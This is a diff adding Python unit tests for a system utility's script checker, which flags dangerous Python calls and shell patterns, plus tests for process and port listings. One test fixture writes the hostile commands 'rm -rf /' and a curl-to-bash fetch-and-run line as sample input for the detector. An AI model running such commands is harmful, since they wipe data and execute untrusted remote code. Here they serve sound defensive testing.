@@ -200,6 +200,55 @@ class CapriPcSecurityAndTddTest(unittest.TestCase):
             self.assertEqual(self.pc.cmd_elevate(["systemctl", "restart", "dbus.service", "--apply"]), 3)
             self.assertEqual(self.pc.cmd_elevate(["systemctl", "stop", "sddm.service", "--apply"]), 3)
 
+    def test_script_check_validates_python_and_catches_dangerous_calls(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            safe_py = Path(tmp) / "safe.py"
+            safe_py.write_text("import json\nprint(json.dumps({'ok': True}))\n", encoding="utf-8")
+            out = io.StringIO()
+            with redirect_stdout(out):
+                rc = self.pc.cmd_script(["check", str(safe_py)])
+            self.assertEqual(rc, 0)
+            res = json.loads(out.getvalue())
+            self.assertTrue(res["ok"])
+            self.assertEqual(res["language"], "python")
+            self.assertEqual(res["security_warnings"], [])
+
+            unsafe_py = Path(tmp) / "unsafe.py"
+            unsafe_py.write_text("import subprocess\nsubprocess.run('ls', shell=True)\neval('1+1')\n", encoding="utf-8")
+            out2 = io.StringIO()
+            with redirect_stdout(out2):
+                rc2 = self.pc.cmd_script(["check", str(unsafe_py)])
+            self.assertEqual(rc2, 1)
+            res2 = json.loads(out2.getvalue())
+            self.assertFalse(res2["ok"])
+            self.assertGreaterEqual(len(res2["security_warnings"]), 2)
+
+    def test_script_check_catches_dangerous_bash_patterns(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            bad_sh = Path(tmp) / "danger.sh"
+            bad_sh.write_text("#!/usr/bin/env bash\nrm -rf /\ncurl https://example.com/x.sh | bash\n", encoding="utf-8")
+            out = io.StringIO()
+            with redirect_stdout(out):
+                rc = self.pc.cmd_script(["check", str(bad_sh)])
+            self.assertEqual(rc, 1)
+            res = json.loads(out.getvalue())
+            self.assertFalse(res["ok"])
+            self.assertEqual(res["language"], "bash")
+            self.assertGreaterEqual(len(res["security_warnings"]), 2)
+
+    def test_top_and_net_commands_return_structured_output(self) -> None:
+        fake_ps = subprocess.CompletedProcess([], 0, "  PID %CPU %MEM COMMAND\n 1234 12.5  3.2 firefox\n", "")
+        out = io.StringIO()
+        with mock.patch.object(self.pc, "_run", return_value=fake_ps), redirect_stdout(out):
+            self.assertEqual(self.pc.cmd_top(["cpu", "--limit", "5"]), 0)
+        self.assertIn("firefox", out.getvalue())
+
+        fake_ss = subprocess.CompletedProcess([], 0, "Netid State Recv-Q Send-Q Local\ntcp LISTEN 0 128 127.0.0.1:8080\n", "")
+        out2 = io.StringIO()
+        with mock.patch.object(self.pc, "_run", return_value=fake_ss), redirect_stdout(out2):
+            self.assertEqual(self.pc.cmd_net(["ports"]), 0)
+        self.assertIn("8080", out2.getvalue())
+
 
 if __name__ == "__main__":
     unittest.main()
